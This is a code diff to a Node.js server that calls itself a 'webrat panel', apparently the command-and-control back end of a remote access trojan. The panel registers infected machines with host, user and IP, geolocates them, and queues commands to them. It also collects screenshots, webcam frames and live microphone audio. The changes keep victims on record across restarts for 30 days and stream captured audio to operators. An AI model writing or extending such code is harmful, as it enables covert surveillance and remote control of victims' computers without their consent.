@@ -7,6 +7,7 @@ const { execFile } = require('node:child_process');
 const db = require('./db');
 const auth = require('./auth');
 const pages = require('./pages');
+const store = require('./store');
 
 const PORT = Number(process.env.PORT) || 3000;
 const KEY = process.env.ACTIVATION_KEY || '123';
@@ -22,6 +23,64 @@ const RSRC = path.join(TOOLS_BIN, 'rsrc');
 const CLIENTS = new Map();
 const BUILDS = new Map();
 const GEO = new Map();
+
+// ======================================================================
+//  РЕЕСТР КЛИЕНТОВ НА ДИСКЕ
+//  Клиент лежит в CLIENTS и в clients.json. Офлайн-запись не удаляется,
+//  пока не истечёт CLIENT_KEEP_MS или пока её не снимут вручную
+//  (disconnect / uninstall). После рестарта реестр поднимается с диска,
+//  живые машины перерегистрируются сами и снова становятся online.
+// ======================================================================
+const CLIENT_FILE = 'clients.json';
+const CLIENT_KEEP_MS = 30 * 864e5;
+const saveClients = store.writer(CLIENT_FILE, 4000);
+const saveThumbs = store.writer('thumbs.json', 20000);
+
+function persistClients() {
+  const out = {};
+  let n = 0;
+  for (const c of CLIENTS.values()) {
+    if (++n > 600) break;
+    out[c.id] = {
+      id: c.id, first: c.first, last: c.last, host: c.host, os: c.os, user: c.user,
+      ip: c.ip, tag: c.tag, cc: c.cc || '', owner: c.owner || '', build: c.build
+    };
+  }
+  saveClients(out);
+}
+
+function persistThumbs() {
+  const out = {};
+  let n = 0;
+  for (const c of CLIENTS.values()) {
+    if (!c.thumb) continue;
+    if (++n > 600) break;
+    out[c.id] = c.thumb;
+  }
+  saveThumbs(out);
+}
+
+function restoreClients() {
+  const saved = store.read(CLIENT_FILE, {});
+  const thumbs = store.read('thumbs.json', {});
+  const now = Date.now();
+  for (const v of Object.values(saved)) {
+    if (!v || !v.id) continue;
+    if (now - (Number(v.last) || 0) > CLIENT_KEEP_MS) continue;
+    CLIENTS.set(String(v.id), {
+      id: String(v.id), first: Number(v.first) || now, last: Number(v.last) || 0,
+      host: String(v.host || '?'), os: String(v.os || '?'), user: String(v.user || '?'),
+      ip: String(v.ip || '—'), tag: String(v.tag || ''), cc: String(v.cc || ''),
+      thumb: String(thumbs[v.id] || ''), owner: String(v.owner || ''), build: String(v.build || ''),
+      queue: [], out: new Map(), stream: false, scale: 2, stale: true,
+      subs: new Set(), frames: 0, fps: 0,
+      camSubs: new Set(), camFrames: 0, camFps: 0, camFrame: null,
+      audioSubs: new Set(), audioBack: [], audioSeq: 0, audioBytes: 0
+    });
+  }
+  if (CLIENTS.size) console.log(`[clients] восстановлено с диска: ${CLIENTS.size}`);
+}
+restoreClients();
 
 const TYPES = {
   '.css': 'text/css; charset=utf-8',
@@ -211,9 +270,12 @@ setInterval(() => {
 
 setInterval(() => {
   const now = Date.now();
+  let gone = 0;
   for (const [id, c] of CLIENTS) {
-    if (now - c.last > 600000 && c.subs.size === 0 && c.camSubs.size === 0) CLIENTS.delete(id);
+    if (c.subs.size || c.camSubs.size || c.audioSubs.size) continue;
+    if (now - c.last > CLIENT_KEEP_MS) { CLIENTS.delete(id); gone++; }
   }
+  if (gone) { persistClients(); persistThumbs(); }
 }, 60000).unref?.();
 
 for (const c of CLIENTS.values()) c.owner = db.resolveOwner(c.owner);
@@ -239,7 +301,7 @@ const server = http.createServer(async (req, res) => {
         id, first: Date.now(), queue: [], out: new Map(), stream: false, scale: 2,
         subs: new Set(), frames: 0, fps: 0,
         camSubs: new Set(), camFrames: 0, camFps: 0, camFrame: null,
-        audioChunks: [], audioSeq: 0, audioWaiters: new Set(), cc: '', thumb: ''
+        audioSubs: new Set(), audioBack: [], audioSeq: 0, audioBytes: 0, cc: '', thumb: ''
       };
 
       const host = String(b.host || '?').slice(0, 64);
@@ -263,10 +325,12 @@ const server = http.createServer(async (req, res) => {
         ip,
         last: Date.now()
       });
+      c.stale = false;
       CLIENTS.set(id, c);
+      persistClients();
       geo(ip).then((cc) => {
         const cur = CLIENTS.get(id);
-        if (cur) cur.cc = cc;
+        if (cur && cur.cc !== cc) { cur.cc = cc; persistClients(); }
       }).catch(() => {});
       return json(res, 200, { id, ip });
     }
@@ -277,6 +341,7 @@ const server = http.createServer(async (req, res) => {
       const buf = await readRaw(req);
       if (buf.length > 4 && buf[0] === 0xFF && buf[1] === 0xD8) {
         c.thumb = buf.toString('base64');
+        persistThumbs();
       }
       return json(res, 200, { ok: true });
     }
@@ -285,6 +350,7 @@ const server = http.createServer(async (req, res) => {
       const b = await readBody(req);
       const c = CLIENTS.get(String(b.id || ''));
       if (!c) return json(res, 404, { error: 'unknown' });
+      if (c.stale) { c.stale = false; return json(res, 404, { error: 'unknown' }); }
       c.last = Date.now();
       return json(res, 200, { commands: c.queue.splice(0, 8), stream: !!c.stream, scale: c.scale || 2 });
     }
@@ -334,12 +400,15 @@ const server = http.createServer(async (req, res) => {
       const c = CLIENTS.get(String(req.headers['x-id'] || ''));
       if (!c) return json(res, 404, {});
       const buf = await readRaw(req);
-      if (buf.length) {
+      if (buf.length >= 2) {
         c.audioSeq++;
-        c.audioChunks.push({ seq: c.audioSeq, b64: buf.toString('base64') });
-        while (c.audioChunks.length > 80) c.audioChunks.shift();
-        for (const w of c.audioWaiters) w();
-        c.audioWaiters.clear();
+        c.audioBytes = (c.audioBytes || 0) + buf.length;
+        c.audioBack.push(buf);
+        while (c.audioBack.length > 6) c.audioBack.shift();
+        for (const s of c.audioSubs) {
+          if (s.res.writableLength > 192 * 1024) continue;
+          try { s.res.write(buf); } catch {}
+        }
       }
       return json(res, 200, { ok: true });
     }
@@ -491,7 +560,7 @@ const server = http.createServer(async (req, res) => {
     if (action === 'uninstall' && req.method === 'POST') {
       const cid = queue(c.id, 'uninstall', '');
       const out = await waitOut(c, cid, 30000);
-      setTimeout(() => CLIENTS.delete(c.id), 1500);
+      setTimeout(() => { CLIENTS.delete(c.id); persistClients(); persistThumbs(); }, 1500);
       return json(res, 200, out);
     }
 
@@ -531,17 +600,17 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'audio' && req.method === 'GET') {
-      const since = Number(url.searchParams.get('since')) || 0;
-      const collect = () => c.audioChunks.filter((x) => x.seq > since).slice(0, 30).map((x) => x.b64);
-      let chunks = collect();
-      if (!chunks.length) {
-        await new Promise((resolve) => {
-          const t = setTimeout(() => { c.audioWaiters.delete(resolve); resolve(); }, 3000);
-          c.audioWaiters.add(() => { clearTimeout(t); resolve(); });
-        });
-        chunks = collect();
-      }
-      return json(res, 200, { seq: c.audioSeq, chunks });
+      res.writeHead(200, {
+        'Content-Type': 'application/octet-stream',
+        'Cache-Control': 'no-store, no-cache, must-revalidate',
+        'X-Accel-Buffering': 'no'
+      });
+      try { res.socket.setNoDelay(true); } catch {}
+      const sub = { res };
+      c.audioSubs.add(sub);
+      for (const b of c.audioBack) { try { res.write(b); } catch {} }
+      res.on('close', () => c.audioSubs.delete(sub));
+      return;
     }
 
     if (action === 'stats' && req.method === 'GET') {
@@ -551,7 +620,10 @@ const server = http.createServer(async (req, res) => {
     if (action === 'kill' && req.method === 'POST') {
       for (const s of c.subs) { try { s.res.end(); } catch {} }
       for (const s of c.camSubs) { try { s.res.end(); } catch {} }
+      for (const s of c.audioSubs) { try { s.res.end(); } catch {} }
       CLIENTS.delete(c.id);
+      persistClients();
+      persistThumbs();
       return json(res, 200, { ok: true });
     }
 
@@ -777,5 +849,17 @@ const server = http.createServer(async (req, res) => {
 
   return notFound(res);
 });
+
+// Перед деплоем Render присылает SIGTERM: дописываем состояние на диск,
+// чтобы клиенты и сессии не потерялись между процессами.
+function shutdown(sig) {
+  try { saveClients.flush(); } catch {}
+  try { saveThumbs.flush(); } catch {}
+  try { db.flush(); } catch {}
+  console.log(`[exit] ${sig} — состояние сохранено`);
+  process.exit(0);
+}
+process.on('SIGTERM', () => shutdown('SIGTERM'));
+process.on('SIGINT', () => shutdown('SIGINT'));
 
 server.listen(PORT, '0.0.0.0', () => console.log(`webrat panel -> :${PORT}`));
